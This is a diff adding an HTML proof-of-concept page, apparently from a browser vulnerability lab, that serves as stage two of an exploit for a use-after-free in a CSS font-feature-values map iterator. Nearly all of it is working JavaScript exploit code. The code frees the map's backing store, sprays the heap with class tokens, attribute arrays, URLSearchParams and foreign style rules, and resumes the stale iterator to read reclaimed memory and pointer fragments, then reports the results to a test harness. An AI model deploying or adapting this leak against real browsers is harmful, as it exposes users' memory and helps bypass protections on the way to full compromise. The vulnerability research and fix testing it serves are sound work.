@@ -1,0 +1,200 @@
+<!DOCTYPE html>
+<meta charset="utf-8">
+<title>CVE-2026-2441 - stage 2: UAF-read leak via reclaimed aliases backing</title>
+<style>
+  body { font-family: sans-serif; margin: 2em; }
+  pre { background: #f4f4f4; padding: 1em; }
+  @font-feature-values TestFont {
+    @styleset { a: 1; b: 2; c: 3; }
+  }
+</style>
+<div id="bnr" style="font:700 30px monospace;background:#000;color:#fff;padding:6px;white-space:pre-wrap">C2441-RUNNING</div>
+<pre id="log" style="font:14px monospace;white-space:pre-wrap"></pre>
+<script>
+// Stage 2 (leak) for CVE-2026-2441.
+//
+// Stage 1 proved the dangling read: the iterator keeps a raw pointer into the
+// aliases HashMap bucket array (fix e045399a1e snapshots by value). Here:
+//   phase A: take 1 entry, then delete + mass-set → aliases backing is
+//            reallocated, OLD bucket array freed;
+//   phase B: reclaim the freed array with SECRET strings never inserted into
+//            the map;
+//   phase C: resume the dangling iterator. A key/value containing a SECRET =
+//            iterator read OUR reclaimed memory (read-after-free primitive).
+//
+// The harness collects only the FIRST beacon, so this page publishes exactly
+// once — at the end of the phase requested via ?stop=A|B|C (default C).
+// A native crash before that = stage-1-style crash evidence.
+
+const STOP = new URLSearchParams(location.search).get("stop") || "C";
+
+function findRule() {
+  for (const sheet of document.styleSheets) {
+    let rules;
+    try { rules = sheet.cssRules; } catch (_) { continue; }
+    for (const r of rules) {
+      if (r && r.constructor && r.constructor.name === "CSSFontFeatureValuesRule") return r;
+    }
+  }
+  return null;
+}
+
+function publish(out) {
+  window.__LAB_RESULT = {
+    stage: "leak",
+    cve: "CVE-2026-2441",
+    status: "completed",
+    stop: STOP,
+    ...out,
+  };
+  document.getElementById("log").textContent = JSON.stringify(window.__LAB_RESULT, null, 2);
+  var b = document.getElementById("bnr"); if (b) b.textContent = "C2441 VB=" + window.__LAB_RESULT.vulnerableBehavior + " RECLAIMED=" + window.__LAB_RESULT.signals.reclaimedRead + " PTRCAND=" + (window.__LAB_RESULT.pointerCandidates||[]).length;
+}
+
+function rec(it) {
+  const { value, done } = it.next();
+  if (done) return null;
+  const [k, v] = value;
+  return [String(k), typeof v === "number" ? v : String(v)];
+}
+
+const out = { phase: "init", entries: [], reclaimSeen: [], pointerCandidates: [], errors: [] };
+let SECRETS = [];
+
+function main() {
+  const rule = findRule();
+  if (!rule) throw new Error("no CSSFontFeatureValuesRule");
+  const map = rule.styleset;
+  const it = map.entries();
+
+  // ---- phase A: first entry + trigger reallocation (frees old backing) ----
+  out.phase = "A";
+  const e1 = rec(it);
+  if (e1) out.entries.push(e1);
+  if (e1) map.delete(e1[0]);
+  // SHORT keys: StringImpls must NOT land in the freed buffer's size class
+  // (the stale iterator points at the ORIGINAL small bucket buffer)
+  for (let i = 0; i < 120; i++) map.set("z" + i.toString(36), i);
+  if (STOP === "A") return "A-done";
+
+  // ---- phase B1: {String,String}-shaped reclaim for pointer material ------
+  // FIRST allocations after the free (LIFO slot), in priority order:
+  //  (a) SpaceSplitString (class token Vector<String>): 16 tokens x 8B =
+  //      128B — SAME byte size as the freed bucket buffer. Shape = pure
+  //      StringImpl* array: key = token[i] (crash-free), value = low32 of
+  //      token[i+1] = ADDRESS FRAGMENT;
+  //  (b) element attribute arrays {String name, String value};
+  //  (c) URLSearchParams pairs.
+  const splitElems = [];
+  for (let k = 0; k < 16; k++) {
+    const el = document.createElement("div");
+    // 16 tokens -> 128B, 8 tokens -> 64B: cover both bucket size classes
+    const ntok = (k % 2 === 0) ? 16 : 8;
+    el.className = Array.from({ length: ntok }, (_, i) => `t${k}_${i}`).join(" ");
+    document.body.appendChild(el);
+    // force tokenization NOW (materialize the Vector<String>)
+    void el.classList.length;
+    splitElems.push(el);
+  }
+  globalThis.__KEEP5 = splitElems;
+  out.splitSpray = splitElems.length;
+
+  const elems = [];
+  for (let k = 0; k < 16; k++) {
+    const el = document.createElement("div");
+    const n = [3, 4, 6, 8][k % 4];
+    for (let i = 0; i < n; i++) el.setAttribute(`a${k}k${i}`, `w${k}k${i}_${"L".repeat(16)}`);
+    document.body.appendChild(el);
+    elems.push(el);
+  }
+  globalThis.__KEEP4 = elems;
+  out.elemSpray = elems.length;
+
+  const params = [];
+  for (let k = 0; k < 16; k++) {
+    const sp = new URLSearchParams();
+    const n = [3, 4, 6, 8][k % 4];
+    for (let i = 0; i < n; i++) sp.append(`q${k}n${i}`, `v${k}n${i}_${"L".repeat(16)}`);
+    params.push(sp);
+  }
+  globalThis.__KEEP3 = params;
+  out.paramSpray = params.length;
+
+  // ---- phase B2: foreign font-feature maps (same-size {String,u32}) ------
+  out.phase = "B";
+  const foreignRules = [];
+  for (let f = 0; f < 24; f++) {
+    const n = 2 + (f % 6); // 2..7 entries
+    const decls = Array.from({ length: n }, (_, i) => `f${f}x${i}: ${i + 1};`).join(" ");
+    const st = document.createElement("style");
+    st.textContent = `@font-feature-values RF${f} { @styleset { ${decls} } }`;
+    document.head.appendChild(st);
+    for (const sheet of document.styleSheets) {
+      let rules;
+      try { rules = sheet.cssRules; } catch (_) { continue; }
+      for (const r of rules) {
+        if (r && r.constructor && r.constructor.name === "CSSFontFeatureValuesRule" &&
+            String(r.cssText).includes(`RF${f} `)) {
+          foreignRules.push(r);
+          const it2 = r.styleset.entries();
+          it2.next(); // materialize the buffer NOW
+        }
+      }
+    }
+  }
+  out.foreignCount = foreignRules.length;
+  globalThis.__KEEP2 = foreignRules;
+  if (STOP === "B") return "B-done";
+
+  // ---- phase C: resume the dangling iterator -----------------------------
+  out.phase = "C";
+  for (let i = 0; i < 8; i++) {
+    let e;
+    try { e = rec(it); } catch (err) { out.errors.push("C" + i + ":" + String(err).slice(0, 80)); break; }
+    if (!e) { out.doneAt = i; break; }
+    out.entries.push(e);
+    const [k, v] = e;
+    const vs = String(v);
+    // foreign keys f<n>x<i> never existed in the original map: seeing one =
+    // the dangling iterator read a REPLACED buffer (UAF-read)
+    if (/^f\d+x\d+$/.test(k)) out.reclaimSeen.push(e);
+    // URLSearchParams names q<n>n<i> = {String,String} overlay worked
+    if (/^q\d+n\d+$/.test(k)) out.reclaimSeen.push(e);
+    // element attribute names a<n>k<i> = attribute-array {String,String} overlay
+    if (/^a\d+k\d+$/.test(k)) out.reclaimSeen.push(e);
+    // class tokens t<n>_<i> = SpaceSplitString Vector<String> overlay
+    if (/^t\d+_\d+$/.test(k)) out.reclaimSeen.push(e);
+    // any value far beyond the authored u32 range (0..119) = raw bytes from a
+    // reclaimed {String,String} pair = low-32 of a StringImpl pointer
+    if (typeof v === "number" && v > 65539) out.pointerCandidates.push(e);
+    if (SECRETS.some((sec) => k.includes(sec) || vs.includes(sec))) out.reclaimSeen.push(e);
+  }
+  return "done";
+}
+
+try {
+  out.phase = main();
+} catch (e) {
+  out.errors.push(String(e).slice(0, 200));
+  out.phase = "error";
+}
+
+const leaked = out.reclaimSeen.length > 0;
+publish({
+  ...out,
+  entries: out.entries.slice(0, 20),
+  reclaimSeen: out.reclaimSeen.slice(0, 10),
+  pointerCandidates: (out.pointerCandidates || []).slice(0, 10),
+  signals: {
+    reclaimedRead: leaked,
+    pointerFragment: (out.pointerCandidates || []).length > 0,
+    sawEntries: out.entries.length > 0,
+  },
+  // leak established: iterator returned content planted AFTER the backing was
+  // freed (read-after-free of reclaimed memory); pointerFragment = uint32
+  // outside the authored range = raw pointer material from a {String,String}
+  // overlay
+  vulnerableBehavior: leaked || (out.pointerCandidates || []).length > 0,
+  fixedBehavior: false,
+});
+</script>
